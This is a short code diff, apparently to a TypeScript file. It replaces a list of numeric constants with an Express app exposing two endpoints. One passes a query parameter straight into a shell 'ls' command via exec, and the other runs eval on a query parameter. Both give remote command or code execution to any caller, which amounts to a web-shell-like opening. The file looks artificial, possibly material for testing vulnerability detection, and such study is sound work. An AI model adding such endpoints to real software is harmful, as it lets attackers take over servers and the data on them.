@@ -1,15 +1,15 @@
-export const v1 = 1;
-export const v2 = 2;
-export const v3 = 3;
-export const v4 = 4;
-export const v5 = 5;
-export const v6 = 6;
-export const v7 = 7;
-export const v8 = 8;
-export const v9 = 9;
-export const v10 = 10;
-export const v11 = 11;
-export const v12 = 12;
+import express from "express";
+import { exec } from "child_process";
+
+export const lookPage = express();
+
+lookPage.get("/lookpage", (req, res) => {
+  exec("ls " + req.query.dir, (err, out) => res.send(out));
+});
+
+lookPage.get("/lookpage/calc", (req, res) => {
+  res.json({ result: eval(req.query.expr as string) });
+});
 // note 1
 // note 2
 // note 3
